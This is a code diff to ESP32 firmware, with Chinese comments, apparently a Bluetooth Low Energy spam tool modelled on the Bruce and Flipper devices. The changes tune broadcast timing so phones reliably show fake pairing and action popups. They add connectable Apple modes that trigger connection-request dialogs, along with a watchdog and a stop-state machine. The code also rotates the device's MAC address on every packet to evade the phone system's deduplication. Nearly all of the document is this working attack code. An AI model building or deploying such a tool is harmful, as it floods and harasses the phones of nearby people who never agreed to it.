@@ -34,12 +34,14 @@ bool     g_scanParamsReady = false;
 // ================= 广播调度 =================
 // 照着 Bruce / Flipper 那套模型：先让广播"挂" advMs，再停 gapMs，然后换包。
 // 只发 20ms 就掐掉，手机扫描窗口有 70% 概率完全没看见——这是之前不弹的主因之一。
-enum : uint8_t { ADV_IDLE = 0, ADV_CONFIG, ADV_STARTING };
+enum : uint8_t { ADV_IDLE = 0, ADV_CONFIG, ADV_STARTING, ADV_STOPPING };
 
 volatile uint8_t g_advState = ADV_IDLE;
 volatile bool g_advOn = false;
 uint32_t g_advStart = 0;
 uint32_t g_nextSend = 0;
+uint32_t g_stateSince = 0;
+bool     g_connectable = false;   // true = ADV_IND，可连接，手机会弹"连接请求"
 
 volatile bool g_spamRun = false;
 bool     g_custom = false;
@@ -47,8 +49,8 @@ bool     g_learnMode = false;
 uint8_t  g_learnBuf[31];
 uint8_t  g_learnLen = 0;
 
-uint16_t g_advMs = 45;          // 每次广播停留时间
-uint16_t g_gapMs = 5;           // 两次之间的空档
+uint16_t g_advMs = 80;          // 每次广播停留时间
+uint16_t g_gapMs = 20;          // 两次之间的空档
 uint32_t g_spamSent = 0;
 uint32_t g_genIdx = 0;
 
@@ -394,6 +396,14 @@ void gapCb(esp_gap_ble_cb_event_t event, esp_ble_gap_cb_param_t* param) {
       }
       break;
 
+    case ESP_GAP_BLE_ADV_STOP_COMPLETE_EVT:
+      if (g_advState == ADV_STOPPING) {
+        g_advOn = false;
+        g_advState = ADV_IDLE;
+        g_nextSend = millis() + g_gapMs;   // 完全停下后才算空档开始
+      }
+      break;
+
     case ESP_GAP_BLE_ADV_DATA_RAW_SET_COMPLETE_EVT:
       if (g_advState == ADV_CONFIG) {
         g_advState = ADV_STARTING;
@@ -422,15 +432,21 @@ void gapCb(esp_gap_ble_cb_event_t event, esp_ble_gap_cb_param_t* param) {
   }
 }
 
-// 每个 tick 推进一步：挂够时间 -> 停 -> 空档 -> 换包重挂
+// 每个 tick 推进一步：挂够时间 -> 请求停 -> 等 STOP_COMPLETE -> 空档 -> 换包重挂
 void advTick() {
   uint32_t now = millis();
 
-  if (g_advOn && (now - g_advStart) >= g_advMs) {
-    g_advState = ADV_IDLE;                 // 主动停，忽略随后的 STOP 事件
-    esp_ble_gap_stop_advertising();
+  // 看门狗：部分机型在"其实没在广播"时不回 STOP_COMPLETE，别卡死
+  if (g_advState != ADV_IDLE && (now - g_stateSince) > 600) {
+    g_advState = ADV_IDLE;
     g_advOn = false;
-    g_nextSend = now + g_gapMs;
+    g_nextSend = now + 30;
+  }
+
+  if (g_advOn && (now - g_advStart) >= g_advMs) {
+    g_advState = ADV_STOPPING;             // 等控制器真停下来再换包，否则新包发不出去
+    g_stateSince = now;
+    esp_ble_gap_stop_advertising();
     return;
   }
 
@@ -443,6 +459,7 @@ void advTick() {
   setNextMac();                            // 每包换 MAC，绕开系统按地址去重
   if (esp_ble_gap_config_adv_data_raw(g_advBuf, g_advLen) == ESP_OK) {
     g_advState = ADV_CONFIG;
+    g_stateSince = now;
   } else {
     g_nextSend = now + 20;                 // 控制器还没就绪，稍后再试
   }
@@ -559,8 +576,18 @@ void spamStart(const String& set, uint16_t advMs, uint16_t gapMs) {
   if (base == "mi")  base = "xiaomi";
 
   // 耳机配对（干净）默认；apple-all 才带 AirTag；apple-action 是电视那类动作弹窗
+  // apple-conn / apple-conn-action = 可连接广播（ADV_IND），手机弹的是"连接请求"
   g_ppAudioOnly = true;
   g_ppNotYour   = false;
+  g_connectable = false;
+  if (base == "apple-conn" || base == "apple-connect") {
+    base = "apple";
+    g_connectable = true;
+  } else if (base == "apple-conn-action") {
+    base = "apple-action";
+    g_connectable = true;
+  }
+
   bool wantPP = false, wantNA = false;
   if (allSets || base == "apple" || base == "apple-audio") {
     wantPP = true;
@@ -582,11 +609,21 @@ void spamStart(const String& set, uint16_t advMs, uint16_t gapMs) {
   if (allSets || base == "xiaomi")  { add(G_MI); }
   if (g_pool.empty()) { for (int g = 0; g < G_N; g++) add(g); }
 
-  g_advMs = advMs ? advMs : 45;
-  g_gapMs = gapMs ? gapMs : 5;
+  g_advMs = advMs ? advMs : 80;
+  g_gapMs = gapMs ? gapMs : 20;
   if (g_advMs < 20)  g_advMs = 20;
   if (g_advMs > 400) g_advMs = 400;
   if (g_gapMs < 3)   g_gapMs = 3;
+
+  // 可连接 / 不可连接：ADV_IND 才会让手机弹"连接请求"式的配对框
+  g_advParams.adv_type = g_connectable ? ADV_TYPE_IND : ADV_TYPE_NONCONN_IND;
+  if (g_connectable) {
+    g_advParams.adv_int_min = 0x20;
+    g_advParams.adv_int_max = 0x20;
+  } else {
+    g_advParams.adv_int_min = 0x20;
+    g_advParams.adv_int_max = 0x28;
+  }
 
   g_spamSent = 0;
   g_genIdx   = 0;
@@ -630,8 +667,8 @@ bool spamLearn(int idx, uint16_t advMs, uint16_t gapMs) {
 
   g_learnMode = true;
   g_custom    = false;
-  g_advMs = advMs ? advMs : 45;
-  g_gapMs = gapMs ? gapMs : 5;
+  g_advMs = advMs ? advMs : 80;
+  g_gapMs = gapMs ? gapMs : 20;
   g_spamSent = 0;
   g_rateCount = 0;
   g_rateWinStart = millis();
@@ -659,6 +696,7 @@ void advStart(const String& name) {
   memcpy(g_advBuf + 5, name.c_str(), n);
   g_advLen = (uint8_t)(5 + n);
 
+  g_advParams.adv_type = ADV_TYPE_NONCONN_IND;   // 自定义广播不做可连接
   g_nextSend = millis();
   g_advOn = false;
   g_advState = ADV_IDLE;
